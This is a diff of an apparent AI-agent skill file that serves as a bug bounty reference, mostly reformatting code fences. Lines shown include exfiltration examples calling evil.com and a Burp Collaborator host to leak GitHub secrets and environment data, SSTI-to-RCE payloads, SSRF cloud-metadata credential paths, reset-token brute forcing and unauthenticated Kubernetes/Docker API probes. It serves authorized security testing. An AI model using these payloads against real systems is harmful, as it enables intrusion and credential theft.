@@ -3,9 +3,9 @@ name: bb-local-toolkit
 description: Complete bug bounty workflow — recon (subdomain enumeration, asset discovery, fingerprinting, HackerOne scope, source code audit), pre-hunt learning (disclosed reports, tech stack research, mind maps, threat modeling), vulnerability hunting (IDOR, SSRF, XSS, auth bypass, CSRF, race conditions, SQLi, XXE, file upload, business logic, GraphQL, HTTP smuggling, cache poisoning, OAuth, timing side-channels, OIDC, SSTI, subdomain takeover, cloud misconfig, ATO chains, agentic AI), LLM/AI security testing (chatbot IDOR, prompt injection, indirect injection, ASCII smuggling, exfil channels, RCE via code tools, system prompt extraction, ASI01-ASI10), A-to-B bug chaining (IDOR→auth bypass, SSRF→cloud metadata, XSS→ATO, open redirect→OAuth theft, S3→bundle→secret→OAuth), bypass tables (SSRF IP bypass, open redirect bypass, file upload bypass), language-specific grep (JS prototype pollution, Python pickle, PHP type juggling, Go template.HTML, Ruby YAML.load, Rust unwrap), and reporting (7-Question Gate, 4 validation gates, human-tone writing, templates by vuln class, CVSS 3.1, PoC generation, always-rejected list, conditional chain table, submission checklist). Use for ANY bug bounty task — starting a new target, doing recon, hunting specific vulns, auditing source code, testing AI features, validating findings, or writing reports.
 ---
 
-# Local Tool Orchestration
+# General-Purpose Bug Bounty Reference
 
-ffuf, scanners, wordlists, CLI command reference. Tool location and execution for recon and hunting.
+Tool commands, hunter mindset, and methodology spanning all 12 phases — recon, hunting, validation, chaining, and reporting. Use when you need local tool paths (ffuf, x8, wordlists), hunting approach, or cross-phase workflow guidance.
 
 ## THE ONLY QUESTION THAT MATTERS
 
@@ -653,12 +653,12 @@ SeLeCt * FrOm uSeRs
 ## GraphQL
 
 ### Introspection (alone = Informational, but reveals attack surface)
-```graphql
+```
 { __schema { types { name fields { name type { name } } } } }
 ```
 
 ### Missing Field-Level Auth
-```graphql
+```
 # User query returns only own data
 { user(id: 1) { name email } }
 # But node() bypasses per-object auth:
@@ -666,7 +666,7 @@ SeLeCt * FrOm uSeRs
 ```
 
 ### Batching Attack (Rate Limit Bypass)
-```json
+```
 [
   {"query": "{ login(email: \"user@test.com\", password: \"pass1\") }"},
   {"query": "{ login(email: \"user@test.com\", password: \"pass2\") }"},
@@ -717,7 +717,7 @@ When target has AI agents with tool access, these are the 10 attack classes:
 - [ ] Use Burp "HTTP Request Smuggler" extension -- detects automatically
 
 ### CL.TE Example
-```http
+```
 POST / HTTP/1.1
 Host: target.com
 Content-Length: 13
@@ -746,7 +746,7 @@ Frontend reads Content-Length: 13 -> sends all. Backend reads Transfer-Encoding 
 
 ### Recon: Finding Workflow Files
 
-```bash
+```
 # Clone target's public repos, then:
 find . -name "*.yml" -path "*/.github/workflows/*" | head -50
 
@@ -778,7 +778,7 @@ github.head_ref
 ```
 
 - [ ] **Expression injection** — `${{ github.event.issue.title }}` in `run:` block = RCE
-  ```yaml
+  ```
   # VULNERABLE — attacker creates issue with title: a]]; curl https://evil.com/$(env | base64) #
   run: echo "${{ github.event.issue.title }}"
 
@@ -788,7 +788,7 @@ github.head_ref
   run: echo "$TITLE"
   ```
 - [ ] **Environment variable injection** — untrusted input → `$GITHUB_ENV`
-  ```yaml
+  ```
   # VULNERABLE — attacker injects newline + arbitrary VAR=VALUE
   run: echo "BRANCH=${{ github.head_ref }}" >> $GITHUB_ENV
 
@@ -803,7 +803,7 @@ github.head_ref
 - [ ] **PATH injection** — untrusted input → `$GITHUB_PATH` = arbitrary binary execution
 - [ ] **Output clobbering** — untrusted input → `$GITHUB_OUTPUT` without heredoc delimiter = downstream job manipulation
 - [ ] **Argument injection** — untrusted input as CLI argument (e.g., `docker run ${{ ... }}`)
-  ```yaml
+  ```
   # VULNERABLE
   run: docker run ${{ github.event.pull_request.body }}
 
@@ -819,7 +819,7 @@ github.head_ref
 **Root cause**: Privileged triggers (`pull_request_target`, `workflow_run`) checkout attacker's PR code, which then runs with repository secrets.
 
 - [ ] **Untrusted checkout** — `actions/checkout` on `pull_request_target` without explicit safe ref
-  ```yaml
+  ```
   # VULNERABLE — checks out attacker's PR code with repo secrets
   on: pull_request_target
   jobs:
@@ -840,7 +840,7 @@ github.head_ref
 - [ ] **Cache poisoning** — untrusted checkout → build → cache write → trusted workflow reads poisoned cache
 - [ ] **Cache poisoning (poisonable step)** — unsafe checkout followed by build step before cache save
 - [ ] **Artifact poisoning** — `actions/download-artifact` from untrusted `workflow_run` without validation
-  ```yaml
+  ```
   # VULNERABLE — downloads artifact from untrusted workflow, then executes it
   on: workflow_run
   steps:
@@ -850,7 +850,7 @@ github.head_ref
   # FIXED — verify artifact hash/signature before execution
   ```
 - [ ] **Artipacked** — `actions/checkout` with `persist-credentials: true` (default) leaks `.git/config` credentials in uploaded artifacts
-  ```yaml
+  ```
   # FIXED
   - uses: actions/checkout@v4
     with:
@@ -860,7 +860,7 @@ github.head_ref
 ### Category 3: Supply Chain & Dependency Security (CICD-SEC-08)
 
 - [ ] **Unpinned actions** — `uses: actions/checkout@v4` (mutable tag) instead of SHA pin
-  ```yaml
+  ```
   # VULNERABLE — tag can be force-pushed
   uses: actions/checkout@v4
 
@@ -877,14 +877,14 @@ github.head_ref
 
 - [ ] **Secret exfiltration** — `curl https://evil.com/${{ secrets.TOKEN }}` in workflow
 - [ ] **Secrets in artifacts** — uploaded artifacts contain `.env`, credentials, or hidden files
-  ```yaml
+  ```
   # FIXED — exclude hidden files
   - uses: actions/upload-artifact@v4
     with:
       include-hidden-files: false
   ```
 - [ ] **Unmasked secrets** — `fromJson()` derived values bypass GitHub's automatic masking
-  ```yaml
+  ```
   # FIXED — manually mask derived secrets
   run: |
     TOKEN=$(echo '${{ secrets.JSON_CREDS }}' | jq -r '.token')
@@ -925,7 +925,7 @@ github.head_ref
 
 ### Expression Injection PoC Template
 
-```bash
+```
 # Step 1: Create an issue with injection payload in title
 gh issue create --repo TARGET/REPO --title '"; curl https://ATTACKER.burpcollaborator.net/$(cat $GITHUB_ENV | base64 -w0) #' --body "test"
 
@@ -1075,7 +1075,7 @@ sisakulint findings are **potentially exploitable** — not confirmed bugs. Ever
 {{7*7}}          -> 49 = Jinja2 / Twig / generic
 ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 <%= 7*7 %>       -> 49 = ERB (Ruby)
-#{7*7}           -> 49 = Mako / some Ruby
+# {7*7}           -> 49 = Mako / some Ruby
 *{7*7}           -> 49 = Spring (Thymeleaf)
 {{7*'7'}}        -> 7777777 = Jinja2 (Twig gives 49)
 ```
@@ -1089,12 +1089,12 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 - Search queries reflected in results
 
 ### Jinja2 -> RCE (Python / Flask)
-```python
+```
 {{config.__class__.__init__.__globals__['os'].popen('id').read()}}
 ```
 
 ### Twig -> RCE (PHP / Symfony)
-```php
+```
 {{["id"]|filter("system")}}
 ```
 
@@ -1104,14 +1104,14 @@ ${7*7}           -> 49 = Freemarker / Pebble / Velocity
 ```
 
 ### ERB -> RCE (Ruby on Rails)
-```ruby
+```
 <%= `id` %>
 ```
 
 ## Subdomain Takeover
 
 ### Detection
-```bash
+```
 # Check for dangling CNAMEs
 cat /tmp/subs.txt | dnsx -silent -cname -resp | grep -i "CNAME" | tee /tmp/cnames.txt
 # Look for CNAMEs to: github.io, heroku.com, azurewebsites.net, netlify.app, s3.amazonaws.com
@@ -1139,7 +1139,7 @@ cat /tmp/subs.txt | dnsx -silent -cname -resp | grep -i "CNAME" | tee /tmp/cname
 ## ATO -- Account Takeover (Complete Taxonomy)
 
 ### Path 1: Password Reset Poisoning (Host Header Injection)
-```bash
+```
 POST /forgot-password
 Host: attacker.com
 Content-Type: application/x-www-form-urlencoded
@@ -1152,7 +1152,7 @@ email=victim@company.com
 After clicking reset link, if page loads external resources -> token in Referer header to external domain.
 
 ### Path 3: Predictable / Weak Reset Tokens
-```bash
+```
 # If token < 16 hex chars or numeric only -> brute-forceable
 ffuf -u "https://target.com/reset?token=FUZZ" -w <(seq -w 000000 999999) -fc 404 -t 50
 ```
@@ -1161,7 +1161,7 @@ ffuf -u "https://target.com/reset?token=FUZZ" -w <(seq -w 000000 999999) -fc 404
 Request token -> wait 2 hours -> use it -> still works? Request token #1 -> request token #2 -> use token #1 -> still works?
 
 ### Path 5: Email Change Without Re-Authentication
-```bash
+```
 PUT /api/user/email
 {"new_email": "attacker@evil.com"}
 # If no current_password required -> attacker changes email -> locks out victim
@@ -1176,7 +1176,7 @@ GET /login -> note Set-Cookie session=XYZ -> Log in -> does session ID change? I
 ## Cloud / Infra Misconfigs
 
 ### S3 / GCS / Azure Blob
-```bash
+```
 # S3 public listing
 aws s3 ls s3://target-bucket-name --no-sign-request
 
@@ -1187,7 +1187,7 @@ done
 ```
 
 ### EC2 Metadata (via SSRF)
-```bash
+```
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
 # Returns role name, then:
 http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE-NAME
@@ -1201,7 +1201,7 @@ http://169.254.169.254/metadata/instance?api-version=2021-02-01
 ```
 
 ### Firebase Open Rules
-```bash
+```
 curl -s "https://TARGET-APP.firebaseio.com/.json"
 # If data returned -> open read
 curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
@@ -1209,14 +1209,14 @@ curl -s -X PUT "https://TARGET-APP.firebaseio.com/test.json" -d '"pwned"'
 ```
 
 ### Exposed Admin Panels
-```bash
+```
 /jenkins       /grafana       /kibana        /elasticsearch
 /swagger-ui.html  /api-docs   /phpMyAdmin    /adminer.php
 /.env          /config.json   /server-status /actuator/env
 ```
 
 ### Kubernetes / Docker
-```bash
+```
 # K8s API (unauthenticated):
 curl -sk https://TARGET:6443/api/v1/namespaces/default/pods
 # Docker API:
@@ -1482,7 +1482,7 @@ When payout is being downgraded, use these counters:
 
 To use this as an OpenCode agent, copy this file to your agents directory:
 
-```bash
+```
 cp SKILL.md .opencode/agents/bb-local-toolkit/SKILL.md
 ```
 
